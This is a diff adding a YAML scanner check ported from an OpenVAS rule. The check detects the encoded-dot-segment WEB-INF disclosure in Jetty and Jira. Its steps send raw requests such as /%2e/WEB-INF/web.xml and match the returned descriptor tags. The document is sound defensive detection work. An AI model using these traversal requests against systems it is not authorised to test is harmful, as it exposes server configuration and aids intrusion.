@@ -1,0 +1,128 @@
+# Ported from OpenVAS/Greenbone NVT 2021/gb_web-inf_dotencoding_info_disclosure.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.117480, GPL-2.0-only). Same requests and the same two
+# line-anchored web.xml patterns (egrep, per line) as the NASL.
+#
+# Differences from the NASL (detection improvements):
+#  - also probes Jira deployed under the common `/jira` context (`/jira/s/noctis/_`),
+#    which the NASL only reaches if its crawler happens to find it;
+#  - all requests go out verbatim over tcp_connect, so `%2e`, `%u002e` and `.%00` reach
+#    the server undecoded (an HTTP client would normalise them away);
+#  - the evidence carries only the matched opening tag, never the descriptor body.
+uid: d20dbd6f-f538-4bf4-bf7c-88f6f636d576
+name: "'/%2e/WEB-INF/' Information Disclosure (Jetty / Jira)"
+description: >-
+  Servlet containers must never serve /WEB-INF/ content. Eclipse Jetty 9.4.37-9.4.42
+  (CVE-2021-28164, CVE-2021-34429) and Atlassian Jira Server/DC (CVE-2020-29453) decode
+  an encoded dot segment (`%2e`, `%u002e`, `.%00`) after the security check, so a request
+  such as /%2e/WEB-INF/web.xml returns the deployment descriptor. The feed reads
+  /WEB-INF/web.xml through each encoding (read-only) and reports only when the plain
+  /WEB-INF/web.xml is NOT already readable, so the leak is attributable to the bypass.
+cves: [CVE-2020-29453, CVE-2021-28164, CVE-2021-34429]
+cvss: 5.3
+severity: medium
+category: file-read
+confidence_base: 0.35
+tags: [path-traversal, information-disclosure, jetty, jira, atlassian, web-inf]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2020-29453"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2021-28164"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2021-34429"
+  - "https://github.com/eclipse/jetty.project/security/advisories/GHSA-v7ff-8wcx-gmc5"
+  - "https://github.com/eclipse/jetty.project/security/advisories/GHSA-vjv5-gp2w-65vm"
+  - "https://jira.atlassian.com/browse/JRASERVER-72014"
+
+steps:
+  # One iteration per context directory: plain request + the three encoded variants,
+  # then a verdict. Every stored result is pre-initialised so a refused connection
+  # (store_as left unset) can't abort the script.
+  - id: init-plain
+    action: set_var
+    var_name: plain
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/context", "/s/noctis/_", "/jira/s/noctis/_"]
+      var: webinf_dir
+
+  - id: init-enc1
+    action: set_var
+    var_name: enc1
+    var_value: {connected: false, banner: ""}
+
+  - id: init-enc2
+    action: set_var
+    var_name: enc2
+    var_value: {connected: false, banner: ""}
+
+  - id: init-enc3
+    action: set_var
+    var_name: enc3
+    var_value: {connected: false, banner: ""}
+
+  - id: plain-webxml
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{webinf_dir}}/WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: plain
+
+  - id: enc-pct2e
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{webinf_dir}}/%2e/WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: enc1
+
+  - id: enc-u002e
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{webinf_dir}}/%u002e/WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: enc2
+
+  - id: enc-dot-nul
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{webinf_dir}}/.%00/WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: enc3
+
+  - id: verdict
+    action: script
+    store_as: webinf
+    code: |
+      let base = "^\\s*<(web-app( .+|>$)|servlet(-mapping)?>$)";
+      let extra = "^\\s*</(web-app|servlet(-mapping)?)>$";
+      let res = #{ hit: false, url: "", tag: "" };
+      let p = if type_of(plain.banner) == "string" { plain.banner } else { "" };
+      // Plain /WEB-INF/web.xml already readable: a plain exposure, not this bypass.
+      if egrep(base, p) != "" && egrep(extra, p) != "" { return res; }
+      let tries = [
+        [enc1.banner, "/%2e/WEB-INF/web.xml"],
+        [enc2.banner, "/%u002e/WEB-INF/web.xml"],
+        [enc3.banner, "/.%00/WEB-INF/web.xml"]
+      ];
+      for t in tries {
+        let b = if type_of(t[0]) == "string" { t[0] } else { "" };
+        let open = egrep(base, b);
+        if open != "" && egrep(extra, b) != "" {
+          res.hit = true;
+          res.url = webinf_dir + t[1];
+          res.tag = split(open, "\n")[0];
+          break;
+        }
+      }
+      res
+
+  - id: report
+    action: match
+    source: webinf.hit
+    pattern: "^true$"
+    on_match:
+      stop: true
+      finding:
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "WEB-INF/web.xml served via encoded dot segment {{scheme}}://{{target_host}}:{{port}}{{webinf.url}} (plain {{webinf_dir}}/WEB-INF/web.xml not readable) — descriptor opening tag: {{webinf.tag}}"
